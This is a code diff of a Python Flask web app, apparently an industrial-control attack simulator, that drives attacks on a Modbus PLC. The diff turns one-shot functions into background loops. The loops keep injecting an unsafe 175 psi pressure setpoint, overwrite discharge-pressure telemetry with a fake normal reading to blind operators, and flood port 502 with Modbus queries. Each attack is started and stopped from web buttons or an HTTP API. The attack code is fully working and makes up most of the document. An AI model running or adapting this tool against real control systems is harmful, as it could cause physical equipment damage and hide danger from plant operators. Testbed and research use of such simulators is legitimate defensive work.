@@ -2,6 +2,7 @@ import os
 import time
 import json
 import logging
+import threading
 from flask import Flask, render_template_string, request, jsonify
 from pymodbus.client import ModbusTcpClient
 
@@ -19,123 +20,133 @@ HTTP_PORT = int(os.environ.get("HTTP_PORT", 5000))
 # OpenPLC Modbus Register Mapping
 HR_DISCH_PRESS = 0       # HMI Discharge Pressure Telemetry (Scaled x10)
 HR_SETPOINT_PRESS = 1024  # HMI Discharge Pressure Setpoint (Scaled x10)
+HR_CMD_MODE = 1030        # Operating Mode (1 = Auto, 2 = Manual)
+
+
+# Threading & Attack State Control
+attack_flags = {
+    "1": False,  # Attack 1: Setpoint Tampering (T0836)
+    "2": False,  # Attack 2: Telemetry Spoofing (T0856)
+    "3": False   # Attack 3: Traffic Flooding (T0814)
+}
+
+attack_status_msg = {
+    "1": "Stopped",
+    "2": "Stopped",
+    "3": "Stopped"
+}
+
+state_lock = threading.Lock()  # Ensures thread-safe access to shared state
 
 # ----------------------------------------------------------------------------
-# Synchronous Direct Attack Functions (No Threading)
+# Attacker Functions
 # ----------------------------------------------------------------------------
 
-def run_attack_1(target_setpoint_psi=175.0):
-    """
-    Attack 1 (MITRE T0836 - Modify Parameter):
-    Directly writes an unsafe setpoint (175.0 psi) to Holding Register 1024.
-    """
+def attack_1(target_setpoint_psi=175.0, interval=1.0):
+    """Attack 1: Continuously injects target setpoint (175.0 psi) into HR 1024."""
     scaled_setpoint = int(target_setpoint_psi * 10)
-    result = {
-        "attack": "Attack 1: Setpoint Tampering (MITRE T0836)",
-        "target_psi": target_setpoint_psi,
-        "register": HR_SETPOINT_PRESS,
-        "status": "UNKNOWN"
-    }
-    try:
-        client = ModbusTcpClient(PLC_HOST, port=PLC_PORT, timeout=3)
-        if client.connect():
-            # Read current value
-            rr = client.read_holding_registers(address=HR_SETPOINT_PRESS, count=1)
-            if not rr.isError():
-                result["previous_psi"] = rr.registers[0] / 10.0
-                logging.info(f"[ATTACK-1] Read current setpoint: {result['previous_psi']:.1f} psi")
-            
-            # Write injected setpoint
-            wr = client.write_register(address=HR_SETPOINT_PRESS, value=scaled_setpoint)
-            if not wr.isError():
-                logging.warning(f"[ATTACK-1 SUCCESS] Injected setpoint {target_setpoint_psi} psi into HR {HR_SETPOINT_PRESS}")
-                result["status"] = "SUCCESS"
-                result["message"] = f"Successfully injected setpoint {target_setpoint_psi} psi into HR {HR_SETPOINT_PRESS}"
-            else:
-                logging.error(f"[ATTACK-1 FAILED] Modbus write error: {wr}")
-                result["status"] = "FAILED"
-                result["message"] = f"Modbus write error: {wr}"
-            client.close()
-        else:
-            logging.error(f"[ATTACK-1] Connection failed to {PLC_HOST}:{PLC_PORT}")
-            result["status"] = "FAILED"
-            result["message"] = f"Failed connection to {PLC_HOST}:{PLC_PORT}"
-    except Exception as e:
-        logging.error(f"[ATTACK-1 ERROR] Exception: {e}")
-        result["status"] = "ERROR"
-        result["message"] = str(e)
+    logging.info(f"[ATTACK-1 LOOP STARTED] Target={target_setpoint_psi} psi (HR {HR_SETPOINT_PRESS})")
     
-    return result
-
-def run_attack_2(spoof_disch_psi=120.0):
-    """
-    Attack 2 (MITRE T0856 - Spoof Reporting Message):
-    Directly overwrites discharge pressure register to report fake normal reading (120.0 psi).
-    """
-    scaled_spoof = int(spoof_disch_psi * 10)
-    result = {
-        "attack": "Attack 2: Telemetry Spoofing (MITRE T0856)",
-        "spoofed_psi": spoof_disch_psi,
-        "register": HR_DISCH_PRESS,
-        "status": "UNKNOWN"
-    }
-    try:
-        client = ModbusTcpClient(PLC_HOST, port=PLC_PORT, timeout=2)
-        if client.connect():
-            wr = client.write_register(address=HR_DISCH_PRESS, value=scaled_spoof)
-            if not wr.isError():
-                logging.warning(f"[ATTACK-2 SPOOF] Overwrote HR {HR_DISCH_PRESS} -> {spoof_disch_psi} psi")
-                result["status"] = "SUCCESS"
-                result["message"] = f"Successfully overwrote HR {HR_DISCH_PRESS} with fake reading {spoof_disch_psi} psi"
+    while True:
+        with state_lock:
+            if not attack_flags["1"]:
+                break
+        try:
+            client = ModbusTcpClient(PLC_HOST, port=PLC_PORT, timeout=2)
+            if client.connect():
+                wr = client.write_register(address=HR_SETPOINT_PRESS, value=scaled_setpoint)
+                if not wr.isError():
+                    logging.warning(f"[ATTACK-1 RECURSIVE] Setpoint injected: {target_setpoint_psi} psi")
+                    with state_lock:
+                        attack_status_msg["1"] = f"Active - Injecting {target_setpoint_psi} psi"
+                else:
+                    logging.error(f"[ATTACK-1 ERROR] Write failed: {wr}")
+                    with state_lock:
+                        attack_status_msg["1"] = f"Error writing Modbus register"
+                client.close()
             else:
-                logging.error(f"[ATTACK-2 FAILED] Write error: {wr}")
-                result["status"] = "FAILED"
-                result["message"] = f"Modbus write error: {wr}"
-            client.close()
-        else:
-            logging.error(f"[ATTACK-2] Connection failed to {PLC_HOST}:{PLC_PORT}")
-            result["status"] = "FAILED"
-            result["message"] = f"Connection failed to {PLC_HOST}:{PLC_PORT}"
-    except Exception as e:
-        logging.error(f"[ATTACK-2 ERROR] Exception: {e}")
-        result["status"] = "ERROR"
-        result["message"] = str(e)
+                logging.error(f"[ATTACK-1 ERROR] Cannot connect to {PLC_HOST}:{PLC_PORT}")
+                with state_lock:
+                    attack_status_msg["1"] = f"Connection failed to {PLC_HOST}:{PLC_PORT}"
+        except Exception as e:
+            logging.error(f"[ATTACK-1 EXCEPTION] {e}")
+            with state_lock:
+                attack_status_msg["1"] = f"Exception: {e}"
 
-    return result
+        time.sleep(interval)
 
-def run_attack_3(burst_size=50):
-    """
-    Attack 3 (MITRE T0814 - Denial of Service):
-    Directly executes a rapid-fire burst of Modbus queries against port 502.
-    """
-    result = {
-        "attack": "Attack 3: Modbus Traffic Flooding (MITRE T0814)",
-        "burst_size": burst_size,
-        "status": "UNKNOWN"
-    }
-    try:
-        client = ModbusTcpClient(PLC_HOST, port=PLC_PORT, timeout=1)
-        if client.connect():
-            success_count = 0
-            for _ in range(burst_size):
-                rr = client.read_holding_registers(address=0, count=10)
-                if not rr.isError():
-                    success_count += 1
-            logging.warning(f"[ATTACK-3 FLOOD] Executed burst: {success_count}/{burst_size} queries accepted")
-            result["status"] = "SUCCESS" if success_count > 0 else "FAILED"
-            result["accepted_queries"] = success_count
-            result["message"] = f"Burst complete: {success_count}/{burst_size} rapid queries accepted"
-            client.close()
-        else:
-            logging.error(f"[ATTACK-3] Connection failed during flood attempt")
-            result["status"] = "FAILED"
-            result["message"] = f"Connection failed to {PLC_HOST}:{PLC_PORT}"
-    except Exception as e:
-        logging.error(f"[ATTACK-3 ERROR] Exception during burst: {e}")
-        result["status"] = "ERROR"
-        result["message"] = str(e)
+    logging.info("[ATTACK-1 LOOP TERMINATED]")
+    with state_lock:
+        attack_status_msg["1"] = "Stopped"
 
-    return result
+def attack_2(spoof_psi=120.0, interval=0.3):
+    """Attack 2: Rapidly overwrites telemetry HR 0 with fake normal reading (120.0 psi)."""
+    scaled_spoof = int(spoof_psi * 10)
+    logging.info(f"[ATTACK-2 LOOP STARTED] Telemetry Spoofing fake={spoof_psi} psi (HR {HR_DISCH_PRESS})")
+    
+    while True:
+        with state_lock:
+            if not attack_flags["2"]:
+                break
+        try:
+            client = ModbusTcpClient(PLC_HOST, port=PLC_PORT, timeout=1)
+            if client.connect():
+                wr = client.write_register(address=HR_DISCH_PRESS, value=scaled_spoof)
+                if not wr.isError():
+                    logging.warning(f"[ATTACK-2 RECURSIVE] Telemetry spoofed: {spoof_psi} psi")
+                    with state_lock:
+                        attack_status_msg["2"] = f"Active - Spoofing {spoof_psi} psi (Masking true state)"
+                else:
+                    logging.error(f"[ATTACK-2 ERROR] Write failed: {wr}")
+                    with state_lock:
+                        attack_status_msg["2"] = "Error writing Modbus register"
+                client.close()
+            else:
+                logging.error(f"[ATTACK-2 ERROR] Cannot connect to {PLC_HOST}:{PLC_PORT}")
+                with state_lock:
+                    attack_status_msg["2"] = f"Connection failed to {PLC_HOST}:{PLC_PORT}"
+        except Exception as e:
+            logging.error(f"[ATTACK-2 EXCEPTION] {e}")
+            with state_lock:
+                attack_status_msg["2"] = f"Exception: {e}"
+
+        time.sleep(interval)
+
+    logging.info("[ATTACK-2 LOOP TERMINATED]")
+    with state_lock:
+        attack_status_msg["2"] = "Stopped"
+
+def attack_3(burst_size=50, interval=2.0):
+    """Attack 3: Continuously fires rapid-fire Modbus query bursts against port 502."""
+    logging.info(f"[ATTACK-3 LOOP STARTED] Traffic Flooding burst={burst_size}")
+    
+    while True:
+        with state_lock:
+            if not attack_flags["3"]:
+                break
+        try:
+            client = ModbusTcpClient(PLC_HOST, port=PLC_PORT, timeout=1)
+            if client.connect():
+                success_count = sum(1 for _ in range(burst_size) if not client.read_holding_registers(address=0, count=10).isError())
+                logging.warning(f"[ATTACK-3 RECURSIVE] Burst complete: {success_count}/{burst_size} accepted")
+                with state_lock:
+                    attack_status_msg["3"] = f"Active - Flooding ({success_count}/{burst_size} accepted)"
+                client.close()
+            else:
+                logging.error(f"[ATTACK-3 ERROR] Cannot connect to {PLC_HOST}:{PLC_PORT}")
+                with state_lock:
+                    attack_status_msg["3"] = f"Connection failed to {PLC_HOST}:{PLC_PORT}"
+        except Exception as e:
+            logging.error(f"[ATTACK-3 EXCEPTION] {e}")
+            with state_lock:
+                attack_status_msg["3"] = f"Exception: {e}"
+
+        time.sleep(interval)
+
+    logging.info("[ATTACK-3 LOOP TERMINATED]")
+    with state_lock:
+        attack_status_msg["3"] = "Stopped"
+
 
 # ----------------------------------------------------------------------------
 # Synchronous Flask Web Control UI (No Threading Needed)
@@ -148,59 +159,126 @@ HTML_TEMPLATE = """
 <html lang="en">
 <head>
     <meta charset="UTF-8">
-    <title>OT Attack Simulation Control Panel</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>OT Adversary Toggle Control UI</title>
     <style>
         body { font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; background: #0f172a; color: #f8fafc; padding: 20px; margin: 0; }
-        .container { max-width: 800px; margin: 0 auto; background: #1e293b; padding: 30px; border-radius: 12px; box-shadow: 0 10px 25px rgba(0,0,0,0.5); }
-        h1 { color: #38bdf8; border-bottom: 2px solid #334155; padding-bottom: 10px; margin-top: 0; }
-        .card { background: #334155; padding: 20px; border-radius: 8px; margin-bottom: 20px; }
-        .card h3 { margin-top: 0; color: #f43f5e; }
-        button { background: #ef4444; color: white; border: none; padding: 12px 24px; font-size: 16px; font-weight: bold; border-radius: 6px; cursor: pointer; transition: 0.2s; }
-        button:hover { background: #dc2626; }
-        .btn-spoof { background: #f59e0b; }
-        .btn-spoof:hover { background: #d97706; }
-        .btn-flood { background: #8b5cf6; }
-        .btn-flood:hover { background: #7c3aed; }
-        .result-box { background: #020617; color: #38bdf8; padding: 15px; font-family: monospace; border-radius: 6px; white-space: pre-wrap; margin-top: 15px; border-left: 4px solid #38bdf8; }
+        .container { max-width: 900px; margin: 0 auto; background: #1e293b; padding: 30px; border-radius: 12px; box-shadow: 0 10px 25px rgba(0,0,0,0.5); }
+        .header { display: flex; justify-content: space-between; align-items: center; border-bottom: 2px solid #334155; padding-bottom: 15px; margin-bottom: 25px; }
+        h1 { color: #38bdf8; margin: 0; font-size: 24px; }
+        .global-stop { background: #dc2626; color: white; border: none; padding: 10px 20px; font-weight: bold; border-radius: 6px; cursor: pointer; transition: 0.2s; }
+        .global-stop:hover { background: #b91c1c; }
+        
+        .card { background: #334155; padding: 20px; border-radius: 10px; margin-bottom: 20px; border-left: 6px solid #64748b; transition: 0.3s; }
+        .card.active { border-left-color: #ef4444; background: #1e293b; box-shadow: 0 0 15px rgba(239, 68, 68, 0.2); }
+        .card-header { display: flex; justify-content: space-between; align-items: center; margin-bottom: 10px; }
+        .card h3 { margin: 0; color: #f43f5e; font-size: 18px; }
+        
+        .badge { font-size: 12px; font-weight: bold; padding: 4px 10px; border-radius: 20px; text-transform: uppercase; }
+        .badge-off { background: #475569; color: #cbd5e1; }
+        .badge-on { background: #ef4444; color: white; animation: pulse 1.5s infinite; }
+        
+        @keyframes pulse {
+            0% { opacity: 1; }
+            50% { opacity: 0.6; }
+            100% { opacity: 1; }
+        }
+
+        .btn-group { display: flex; gap: 12px; margin-top: 15px; }
+        .btn-start { background: #22c55e; color: white; border: none; padding: 10px 20px; font-weight: bold; border-radius: 6px; cursor: pointer; flex: 1; transition: 0.2s; }
+        .btn-start:hover { background: #16a34a; }
+        .btn-stop { background: #ef4444; color: white; border: none; padding: 10px 20px; font-weight: bold; border-radius: 6px; cursor: pointer; flex: 1; transition: 0.2s; }
+        .btn-stop:hover { background: #dc2626; }
+        .btn-start:disabled, .btn-stop:disabled { opacity: 0.4; cursor: not-allowed; }
+
+        .status-text { font-family: monospace; font-size: 13px; color: #38bdf8; margin-top: 8px; }
         .info { color: #94a3b8; font-size: 14px; margin-bottom: 20px; }
     </style>
 </head>
 <body>
     <div class="container">
-        <h1>⚡ OT Adversary Manual Control UI</h1>
-        <p class="info">Target PLC: <strong>{{ plc_host }}:{{ plc_port }}</strong> | Mode: <em>Manual Execution (No Threading)</em></p>
-        
-        <div class="card">
-            <h3>Attack 1: Setpoint Injection (MITRE T0836)</h3>
-            <p>Overwrites Holding Register 1024 with an unsafe pressure target (175.0 psi).</p>
-            <form action="/trigger" method="POST">
-                <input type="hidden" name="attack" value="1">
-                <button type="submit">Execute Setpoint Tampering</button>
+        <div class="header">
+            <div>
+                <h1>⚡ OT Adversary Recursive Toggle Control UI</h1>
+                <p class="info" style="margin:5px 0 0 0;">Target PLC: <strong>{{ plc_host }}:{{ plc_port }}</strong></p>
+            </div>
+            <form action="/stop_all" method="POST">
+                <button type="submit" class="global-stop">⏹ EMERGENCY STOP ALL</button>
             </form>
         </div>
 
-        <div class="card">
-            <h3>Attack 2: Telemetry Spoofing (MITRE T0856)</h3>
-            <p>Forces Discharge Pressure Register 0 to report a fake normal reading (120.0 psi).</p>
-            <form action="/trigger" method="POST">
-                <input type="hidden" name="attack" value="2">
-                <button type="submit" class="btn-spoof">Execute Telemetry Blindfold</button>
-            </form>
+        <!-- Attack 1 Card -->
+        <div class="card {% if flags['1'] %}active{% endif %}">
+            <div class="card-header">
+                <h3>Attack 1: Setpoint Injection (MITRE T0836)</h3>
+                <span class="badge {% if flags['1'] %}badge-on{% else %}badge-off{% endif %}">
+                    {% if flags['1'] %}RUNNING (RECURSIVE){% else %}INACTIVE{% endif %}
+                </span>
+            </div>
+            <p style="margin: 5px 0; color: #cbd5e1; font-size: 14px;">Continuously overwrites Holding Register 1024 with an unsafe pressure target (175.0 psi).</p>
+            <div class="status-text">Status: {{ status['1'] }}</div>
+            <div class="btn-group">
+                <form action="/toggle" method="POST" style="flex:1;">
+                    <input type="hidden" name="attack" value="1">
+                    <input type="hidden" name="action" value="start">
+                    <button type="submit" class="btn-start" {% if flags['1'] %}disabled{% endif %}>▶ Start Attack (Toggle ON)</button>
+                </form>
+                <form action="/toggle" method="POST" style="flex:1;">
+                    <input type="hidden" name="attack" value="1">
+                    <input type="hidden" name="action" value="stop">
+                    <button type="submit" class="btn-stop" {% if not flags['1'] %}disabled{% endif %}>⏹ Stop Attack (Toggle OFF)</button>
+                </form>
+            </div>
         </div>
 
-        <div class="card">
-            <h3>Attack 3: Modbus Traffic Flooding (MITRE T0814)</h3>
-            <p>Fires a burst of 50 rapid-fire Modbus read requests against port 502.</p>
-            <form action="/trigger" method="POST">
-                <input type="hidden" name="attack" value="3">
-                <button type="submit" class="btn-flood">Execute Traffic Flood</button>
-            </form>
+        <!-- Attack 2 Card -->
+        <div class="card {% if flags['2'] %}active{% endif %}">
+            <div class="card-header">
+                <h3>Attack 2: Telemetry Spoofing / Blindfold (MITRE T0856)</h3>
+                <span class="badge {% if flags['2'] %}badge-on{% else %}badge-off{% endif %}">
+                    {% if flags['2'] %}RUNNING (RECURSIVE){% else %}INACTIVE{% endif %}
+                </span>
+            </div>
+            <p style="margin: 5px 0; color: #cbd5e1; font-size: 14px;">Continuously overwrites Discharge Pressure Register 0 at high frequency with a fake reading (120.0 psi) to blind HMIs & ADT.</p>
+            <div class="status-text">Status: {{ status['2'] }}</div>
+            <div class="btn-group">
+                <form action="/toggle" method="POST" style="flex:1;">
+                    <input type="hidden" name="attack" value="2">
+                    <input type="hidden" name="action" value="start">
+                    <button type="submit" class="btn-start" {% if flags['2'] %}disabled{% endif %}>▶ Start Attack (Toggle ON)</button>
+                </form>
+                <form action="/toggle" method="POST" style="flex:1;">
+                    <input type="hidden" name="attack" value="2">
+                    <input type="hidden" name="action" value="stop">
+                    <button type="submit" class="btn-stop" {% if not flags['2'] %}disabled{% endif %}>⏹ Stop Attack (Toggle OFF)</button>
+                </form>
+            </div>
         </div>
 
-        {% if result %}
-        <h2>Execution Output</h2>
-        <div class="result-box">{{ result_json }}</div>
-        {% endif %}
+        <!-- Attack 3 Card -->
+        <div class="card {% if flags['3'] %}active{% endif %}">
+            <div class="card-header">
+                <h3>Attack 3: Modbus Traffic Flooding (MITRE T0814)</h3>
+                <span class="badge {% if flags['3'] %}badge-on{% else %}badge-off{% endif %}">
+                    {% if flags['3'] %}RUNNING (RECURSIVE){% else %}INACTIVE{% endif %}
+                </span>
+            </div>
+            <p style="margin: 5px 0; color: #cbd5e1; font-size: 14px;">Continuously fires rapid bursts of Modbus queries against port 502 to saturate controller socket threads.</p>
+            <div class="status-text">Status: {{ status['3'] }}</div>
+            <div class="btn-group">
+                <form action="/toggle" method="POST" style="flex:1;">
+                    <input type="hidden" name="attack" value="3">
+                    <input type="hidden" name="action" value="start">
+                    <button type="submit" class="btn-start" {% if flags['3'] %}disabled{% endif %}>▶ Start Attack (Toggle ON)</button>
+                </form>
+                <form action="/toggle" method="POST" style="flex:1;">
+                    <input type="hidden" name="attack" value="3">
+                    <input type="hidden" name="action" value="stop">
+                    <button type="submit" class="btn-stop" {% if not flags['3'] %}disabled{% endif %}>⏹ Stop Attack (Toggle OFF)</button>
+                </form>
+            </div>
+        </div>
+
     </div>
 </body>
 </html>
@@ -208,42 +286,120 @@ HTML_TEMPLATE = """
 
 @app.route("/", methods=["GET"])
 def index():
-    return render_template_string(HTML_TEMPLATE, plc_host=PLC_HOST, plc_port=PLC_PORT, result=None)
+    with state_lock:
+        flags_copy = dict(attack_flags)
+        status_copy = dict(attack_status_msg)
+    return render_template_string(
+        HTML_TEMPLATE,
+        plc_host=PLC_HOST,
+        plc_port=PLC_PORT,
+        flags=flags_copy,
+        status=status_copy
+    )
 
-@app.route("/trigger", methods=["POST"])
-def trigger():
-    attack_type = request.form.get("attack") or request.args.get("attack")
-    result = {}
-    
-    if attack_type == "1":
-        result = run_attack_1(target_setpoint_psi=175.0)
-    elif attack_type == "2":
-        result = run_attack_2(spoof_disch_psi=120.0)
-    elif attack_type == "3":
-        result = run_attack_3(burst_size=50)
-    else:
-        result = {"error": "Invalid attack selection"}
+@app.route("/toggle", methods=["POST"])
+def toggle():
+    attack_id = request.form.get("attack") or request.args.get("attack")
+    action = request.form.get("action") or request.args.get("action")
+
+    if attack_id in attack_flags:
+        if action == "start":
+            with state_lock:
+                already_active = attack_flags[attack_id]
+                attack_flags[attack_id] = True
+                attack_status_msg[attack_id] = "Starting background recursive loop..."
+            
+            if not already_active:
+                if attack_id == "1":
+                    t = threading.Thread(target=attack_1, name="Worker-Attack-1", daemon=True)
+                    t.start()
+                elif attack_id == "2":
+                    t = threading.Thread(target=attack_2, name="Worker-Attack-2", daemon=True)
+                    t.start()
+                elif attack_id == "3":
+                    t = threading.Thread(target=attack_3, name="Worker-Attack-3", daemon=True)
+                    t.start()
+
+        elif action == "stop":
+            with state_lock:
+                attack_flags[attack_id] = False
+                attack_status_msg[attack_id] = "Stopping loop..."
+
+    with state_lock:
+        flags_copy = dict(attack_flags)
+        status_copy = dict(attack_status_msg)
 
     return render_template_string(
         HTML_TEMPLATE,
         plc_host=PLC_HOST,
         plc_port=PLC_PORT,
-        result=result,
-        result_json=json.dumps(result, indent=2)
+        flags=flags_copy,
+        status=status_copy
     )
 
-@app.route("/api/execute", methods=["POST", "GET"])
-def api_execute():
-    attack_type = request.args.get("attack") or (request.json.get("attack") if request.is_json else None)
-    if attack_type == "1":
-        return jsonify(run_attack_1())
-    elif attack_type == "2":
-        return jsonify(run_attack_2())
-    elif attack_type == "3":
-        return jsonify(run_attack_3())
-    else:
-        return jsonify({"error": "Valid options are attack=1, attack=2, attack=3"}), 400
+@app.route("/stop_all", methods=["POST"])
+def stop_all():
+    with state_lock:
+        for k in attack_flags:
+            attack_flags[k] = False
+            attack_status_msg[k] = "Stopped"
+
+    with state_lock:
+        flags_copy = dict(attack_flags)
+        status_copy = dict(attack_status_msg)
+
+    return render_template_string(
+        HTML_TEMPLATE,
+        plc_host=PLC_HOST,
+        plc_port=PLC_PORT,
+        flags=flags_copy,
+        status=status_copy
+    )
+
+@app.route("/api/status", methods=["GET"])
+def api_status():
+    with state_lock:
+        return jsonify({
+            "plc_host": PLC_HOST,
+            "plc_port": PLC_PORT,
+            "active_flags": attack_flags,
+            "status_messages": attack_status_msg
+        })
+
+@app.route("/api/toggle", methods=["POST", "GET"])
+def api_toggle():
+    attack_id = request.args.get("attack") or (request.json.get("attack") if request.is_json else None)
+    action = request.args.get("action") or (request.json.get("action") if request.is_json else "start")
+    
+    if attack_id not in attack_flags:
+        return jsonify({"error": "Invalid attack. Valid options: 1, 2, or 3"}), 400
+
+    if action == "start":
+        with state_lock:
+            already_active = attack_flags[attack_id]
+            attack_flags[attack_id] = True
+            attack_status_msg[attack_id] = "Starting background recursive loop..."
+
+        if not already_active:
+            if attack_id == "1":
+                threading.Thread(target=attack_1, name="Worker-Attack-1", daemon=True).start()
+            elif attack_id == "2":
+                threading.Thread(target=attack_2, name="Worker-Attack-2", daemon=True).start()
+            elif attack_id == "3":
+                threading.Thread(target=attack_3, name="Worker-Attack-3", daemon=True).start()
+    elif action == "stop":
+        with state_lock:
+            attack_flags[attack_id] = False
+            attack_status_msg[attack_id] = "Stopping loop..."
+
+    with state_lock:
+        return jsonify({
+            "attack": attack_id,
+            "action": action,
+            "active": attack_flags[attack_id],
+            "status": attack_status_msg[attack_id]
+        })
 
 if __name__ == "__main__":
-    logging.info("Starting OT Adversary Manual Control UI (Flask synchronous server)...")
+    logging.info("Starting OT Adversary Toggle Control UI (Recursive Loops)...")
     app.run(host="0.0.0.0", port=HTTP_PORT, debug=False)
